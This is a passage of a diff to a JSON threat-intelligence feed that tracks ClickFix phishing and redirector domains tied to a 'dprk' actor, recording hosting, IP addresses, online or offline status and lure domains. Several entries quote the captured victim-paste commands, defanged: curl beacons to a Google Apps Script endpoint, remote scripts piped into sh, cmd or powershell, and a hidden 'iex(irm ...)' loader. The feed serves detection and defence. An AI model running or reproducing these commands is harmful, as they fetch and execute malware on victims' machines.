-    "cmd.exe /c \"curl.exe -sL -d \"\"id=d6085dc7-f69c-4cd0-8384-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdirectenglish.com.sa%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-18T03%3A31%3A26.846Z\"\" -d \"\"lastShellAt=2026-11-18T03%3A31%3A26.846Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
-   ],
-   "connects_to": [
-    "softify.lat",
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "browse-cloud.codes"
-   ]
-  },
-  {
    "indicator": "dirndl-trachten-design.de",
    "type": "domain",
    "category": "clickfix",
@@ -97110,15 +96962,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=490f48cb-68ec-4a39-9149-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdouble-fix.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A43%3A14.431Z&lastShellAt=2026-11-24T08%3A43%3A14.431Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=e7efcc44-e65d-4269-9395-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdouble-fix.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A37%3A26.836Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A37%3A26.836Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
+    "curl -sL -d \"id=297ff359-5197-4d90-97e0-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdouble-fix.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A30%3A11.177Z&lastShellAt=2026-11-28T22%3A30%3A11.177Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//script-six-tawny[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=32ae3bb3-4609-462a-a29e-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdouble-fix.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T22%3A16%3A33.849Z\"\" -d \"\"lastShellAt=2026-11-28T22%3A16%3A33.849Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -fsSL hxxps[:]//script-six-tawny[.]vercel[.]app/win | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -98016,142 +97869,6 @@
    "lure_from": []
   },
   {
-   "indicator": "dreamhouse.bd",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Phishing page",
-   "status": "online",
-   "first_seen": "2026-11-18",
-   "last_seen": "2026-11-28",
-   "last_online": "2026-11-28",
-   "offline_since": null,
-   "url": "https://dreamhouse.bd/",
-   "brand": null,
-   "product": null,
-   "hosting": "Hostinger",
-   "dns": "dns-parking.com",
-   "ip": "212.1.212.89",
-   "asn": "AS47583",
-   "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-   "country": "US",
-   "ips": [
-    {
-     "ip": "212.1.212.89",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-28"
-    },
-    {
-     "ip": "2a02:4780:44:dd63:4a7b:41d7:8ab2:8a28",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-28"
-    },
-    {
-     "ip": "2a02:4780:84:9a47:6209:57d5:3130:c6f0",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-26"
-    },
-    {
-     "ip": "2a02:4780:43:d7bb:2b2e:4163:4b1b:1e8",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:1296:7143:8dcb:105e:3c9f",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:165c:45f0:141c:ed8f:83b0",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "92.113.23.206",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2.57.91.48",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2.57.91.51",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:42:3fad:3a3b:ef2c:dd14:87e8",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:e0da:9ab2:9bdc:3e88:9505",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-19",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "2a02:4780:84:f6a3:cec1:300c:e0f5:be8",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-25"
-    },
-    {
-     "ip": "88.222.222.10",
-     "asn": "AS47583",
-     "org": "AS-HOSTINGER Hostinger International Limited, CY",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-19"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "dreamhouse.bd",
-     "status": "online",
-     "first_seen": "2026-11-18",
-     "last_seen": "2026-11-28"
-    }
-   ],
-   "actor": "dprk",
-   "actor_link": "linked",
-   "commands": [
-    "curl -sL -d \"id=364d897a-e37e-4522-88b3-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fdreamhouse.bd%2F&os=Mac%2015&lastVisitAt=2026-11-18T04%3A04%3A56.944Z&lastShellAt=2026-11-18T04%3A04%3A56.944Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=7bffdbea-6e77-4ee2-9828-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fdreamhouse.bd%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-18T03%3A31%3A03.882Z\"\" -d \"\"lastShellAt=2026-11-18T03%3A31%3A03.882Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
-   ],
-   "connects_to": [
-    "fingerprint-veri.info"
-   ],
-   "lure_from": [
-    "browse-cloud.codes"
-   ]
-  },
-  {
    "indicator": "dreamking-productions.co.uk",
    "type": "domain",
    "category": "clickfix",
@@ -98492,11 +98209,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-21",
    "last_seen": "2026-10-26",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://www.driverencargo.cl/",
    "brand": null,
    "product": null,
@@ -98518,7 +98235,7 @@
    "hosts": [
     {
      "host": "www.driverencargo.cl",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-21",
      "last_seen": "2026-10-26"
     }
@@ -100652,23 +100369,23 @@
    "product": null,
    "hosting": "Cloudflare (proxied)",
    "dns": "Cloudflare",
-   "ip": "188.114.96.3",
+   "ip": "188.114.97.12",
    "asn": "AS13335",
    "org": "CLOUDFLARENET - Cloudflare, Inc., US",
    "country": null,
    "ips": [
     {
-     "ip": "188.114.96.3",
-     "asn": "AS13335",
-     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
-     "first_seen": "2026-11-25",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "188.114.97.12",
      "asn": "AS13335",
      "org": "CLOUDFLARENET - Cloudflare, Inc., US",
      "first_seen": "2026-11-27",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "188.114.96.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-11-25",
      "last_seen": "2026-11-28"
     },
     {
@@ -110737,11 +110454,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Phishing page",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-21",
    "last_seen": "2026-11-15",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://estrellabusinessgroup.com/",
    "brand": null,
    "product": null,
@@ -110763,7 +110480,7 @@
    "hosts": [
     {
      "host": "estrellabusinessgroup.com",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-21",
      "last_seen": "2026-11-15"
     }
@@ -111876,11 +111593,18 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "2a02:4780:44:aea1:723f:e131:755b:1b51",
+   "ip": "2a02:4780:43:e47d:429b:f9c9:207e:a053",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "2a02:4780:43:e47d:429b:f9c9:207e:a053",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-28",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "2a02:4780:44:aea1:723f:e131:755b:1b51",
      "asn": "AS47583",
@@ -111922,15 +111646,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=19ed5013-f7c1-46cf-9b13-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fevriresorts.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T07%3A06%3A37.126Z&lastShellAt=2026-11-24T07%3A06%3A37.126Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=72d2c646-d005-42e6-b9f1-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fevriresorts.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T06%3A56%3A49.525Z\"\" -d \"\"lastShellAt=2026-11-24T06%3A56%3A49.525Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=0997ea11-2e08-444c-b9c5-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fevriresorts.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A27%3A31.544Z&lastShellAt=2026-11-28T22%3A27%3A31.544Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=51014d47-2885-4671-ac11-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fevriresorts.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T21%3A48%3A09.756Z\"\" -d \"\"lastShellAt=2026-11-28T21%3A48%3A09.756Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -112994,11 +112719,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://fabrichcatalogue.com/",
    "brand": null,
    "product": null,
@@ -113020,7 +112745,7 @@
    "hosts": [
     {
      "host": "fabrichcatalogue.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -113772,11 +113497,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://fark.berlin/",
    "brand": null,
    "product": null,
@@ -113798,7 +113523,7 @@
    "hosts": [
     {
      "host": "fark.berlin",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -114905,23 +114630,23 @@
    "product": null,
    "hosting": "AS Infomaniak Network SA",
    "dns": "infomaniak.ch",
-   "ip": "83.166.138.113",
+   "ip": "2001:1600:4:13:1a66:daff:fe6e:5b8c",
    "asn": "AS29222",
    "org": "Infomaniak-AS Infomaniak Network SA, CH",
    "country": "CH",
    "ips": [
     {
-     "ip": "83.166.138.113",
-     "asn": "AS29222",
-     "org": "Infomaniak-AS Infomaniak Network SA, CH",
-     "first_seen": "2026-10-18",
-     "last_seen": "2026-11-28"
-    },
-    {
      "ip": "2001:1600:4:13:1a66:daff:fe6e:5b8c",
      "asn": "AS29222",
      "org": "Infomaniak-AS Infomaniak Network SA, CH",
      "first_seen": "2026-10-23",
+     "last_seen": "2026-11-28"
+    },
+    {
+     "ip": "83.166.138.113",
+     "asn": "AS29222",
+     "org": "Infomaniak-AS Infomaniak Network SA, CH",
+     "first_seen": "2026-10-18",
      "last_seen": "2026-11-28"
     }
    ],
@@ -116088,11 +115813,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://fenster-sanierung.info/",
    "brand": null,
    "product": null,
@@ -116114,7 +115839,7 @@
    "hosts": [
     {
      "host": "fenster-sanierung.info",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -116182,11 +115907,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://ferienhaus-am-steinberg.de/",
    "brand": null,
    "product": null,
@@ -116208,7 +115933,7 @@
    "hosts": [
     {
      "host": "ferienhaus-am-steinberg.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -116228,11 +115953,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://ferienwohnung-eiderente-werdum.de/",
    "brand": null,
    "product": null,
@@ -116254,7 +115979,7 @@
    "hosts": [
     {
      "host": "ferienwohnung-eiderente-werdum.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -116274,11 +115999,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://ferienwohnung-gutmann.de/",
    "brand": null,
    "product": null,
@@ -116300,7 +116025,7 @@
    "hosts": [
     {
      "host": "ferienwohnung-gutmann.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -116819,11 +116544,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://feuerwehr-emersacker.de/",
    "brand": null,
    "product": null,
@@ -116845,7 +116570,7 @@
    "hosts": [
     {
      "host": "feuerwehr-emersacker.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -117005,11 +116730,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-29",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://fg-cremlingen.de/",
    "brand": null,
    "product": null,
@@ -117031,7 +116756,7 @@
    "hosts": [
     {
      "host": "fg-cremlingen.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-29"
     }
@@ -119503,24 +119228,24 @@
    "product": null,
    "hosting": "IONOS",
    "dns": "IONOS",
-   "ip": "217.160.0.123",
+   "ip": "2001:8d8:100f:f000::200",
    "asn": "AS8560",
    "org": "IONOS-AS IONOS SE, DE",
    "country": "DE",
    "ips": [
+    {
+     "ip": "2001:8d8:100f:f000::200",
+     "asn": "AS8560",
+     "org": "IONOS-AS IONOS SE, DE",
+     "first_seen": "2026-10-26",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "217.160.0.123",
      "asn": "AS8560",
      "org": "IONOS-AS IONOS SE, DE",
      "first_seen": "2026-11-04",
      "last_seen": "2026-11-28"
-    },
-    {
-     "ip": "2001:8d8:100f:f000::200",
-     "asn": "AS8560",
-     "org": "IONOS-AS IONOS SE, DE",
-     "first_seen": "2026-10-26",
-     "last_seen": "2026-11-05"
     }
    ],
    "hosts": [
@@ -123823,8 +123548,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=245b500e-a8e5-45d4-82de-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Ffullkitchen.cn%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A43%3A18.724Z&lastShellAt=2026-11-24T08%3A43%3A18.724Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=ab0f9521-2151-43e4-bb13-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Ffullkitchen.cn%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A37%3A22.370Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A37%3A22.370Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "curl -sL -d \"id=3d6c7dc4-642e-4a1b-9c36-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Ffullkitchen.cn%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A30%3A01.460Z&lastShellAt=2026-11-28T22%3A30%3A01.460Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=9ea5293c-c86a-45cf-a262-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Ffullkitchen.cn%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T22%3A16%3A14.504Z\"\" -d \"\"lastShellAt=2026-11-28T22%3A16%3A14.504Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
    ],
    "connects_to": [
     "softify.lat",
@@ -123834,7 +123559,8 @@
     "api.ipquery.io",
     "tdssecure.beer",
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -124270,11 +123996,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://fussball-ak.de/",
    "brand": null,
    "product": null,
@@ -124303,7 +124029,7 @@
    "hosts": [
     {
      "host": "fussball-ak.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -124323,11 +124049,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://fusschirurgie-in-ingolstadt.de/",
    "brand": null,
    "product": null,
@@ -124349,7 +124075,7 @@
    "hosts": [
     {
      "host": "fusschirurgie-in-ingolstadt.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -125603,11 +125329,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "http://galabau-savucu.de/",
    "brand": null,
    "product": null,
@@ -125629,7 +125355,7 @@
    "hosts": [
     {
      "host": "galabau-savucu.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -126576,11 +126302,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "online",
+   "status": "offline",
    "first_seen": "2026-10-29",
    "last_seen": "2026-10-31",
    "last_online": "2026-11-28",
-   "offline_since": null,
+   "offline_since": "2026-11-28",
    "url": "https://ganzheitliche-chirurgie.de/",
    "brand": null,
    "product": null,
@@ -126602,7 +126328,7 @@
    "hosts": [
     {
      "host": "ganzheitliche-chirurgie.de",
-     "status": "online",
+     "status": "offline",
      "first_seen": "2026-10-29",
      "last_seen": "2026-10-31"
     }
@@ -128154,11 +127880,11 @@
    "backend_for": null,
    "campaign": null,
    "role": "Redirector",
-   "status": "offline",
+   "status": "online",
    "first_seen": "2026-10-25",
    "last_seen": "2026-10-25",
    "last_online": "2026-11-28",
-   "offline_since": "2026-11-28",
+   "offline_since": null,
    "url": "https://gelybr4.com/",
    "brand": null,
    "product": null,
@@ -128180,7 +127906,7 @@
    "hosts": [
     {
      "host": "gelybr4.com",
-     "status": "offline",
+     "status": "online",
      "first_seen": "2026-10-25",
      "last_seen": "2026-10-25"
     }
@@ -130208,11 +129934,18 @@
    "product": null,
    "hosting": "Hostinger",
    "dns": "dns-parking.com",
-   "ip": "92.113.23.42",
+   "ip": "2a02:4780:43:a686:19:f948:cf13:fa37",
    "asn": "AS47583",
    "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
    "country": "DE",
    "ips": [
+    {
+     "ip": "2a02:4780:43:a686:19:f948:cf13:fa37",
+     "asn": "AS47583",
+     "org": "AS-HOSTINGER Hostinger Operations UAB, LT",
+     "first_seen": "2026-11-28",
+     "last_seen": "2026-11-28"
+    },
     {
      "ip": "92.113.23.42",
      "asn": "AS47583",
@@ -135392,15 +135125,16 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=0cb1ef5f-9790-49b4-913c-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgpsprecisions.com%2F&os=Mac%2015&lastVisitAt=2026-11-24T08%3A43%3A17.520Z&lastShellAt=2026-11-24T08%3A43%3A17.520Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=1c3a414f-b8db-4a8e-b7e7-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgpsprecisions.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-24T08%3A37%3A05.855Z\"\" -d \"\"lastShellAt=2026-11-24T08%3A37%3A05.855Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
+    "curl -sL -d \"id=58f985bb-00d2-4d94-b203-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fgpsprecisions.com%2F&os=Mac%2015&lastVisitAt=2026-11-28T22%3A29%3A41.000Z&lastShellAt=2026-11-28T22%3A29%3A41.000Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=97c16ecf-bbc3-4a27-ad47-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fgpsprecisions.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-11-28T22%3A16%3A02.867Z\"\" -d \"\"lastShellAt=2026-11-28T22%3A16%3A02.867Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "codes-veri.beer"
    ]
   },
   {
@@ -135994,8 +135728,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
